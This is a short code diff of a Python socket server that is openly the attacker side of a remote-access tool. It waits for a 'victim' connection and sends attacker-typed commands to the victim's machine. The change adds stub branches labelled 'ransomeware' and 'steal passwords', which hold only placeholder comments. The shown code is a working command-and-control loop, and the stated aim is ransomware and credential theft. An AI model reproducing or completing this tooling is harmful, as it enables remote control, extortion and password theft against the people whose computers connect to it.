@@ -8,14 +8,20 @@ with socket.socket() as soc:
     print("Waiting for a connection...")
     client, address = soc.accept()  # Wait for connection from the victim
     print(f"Connection established with {address}")
-    #ransomware
 
     command = ""
     while command.lower() != "q":
         command = input("Enter Command>>> ")  # Attacker enters command
         if not command.strip():
             continue 
-        client.send(command.encode())  # Send command to victim
+        if command == "ransomeware":
+            #run ransomware
+            pass
+        elif command == "steal passwords":
+            #run password_stealing
+            pass
+        else:
+            client.send(command.encode())  # Send command to victim
         
         # Receive response from the client
         output = client.recv(4096).decode() 
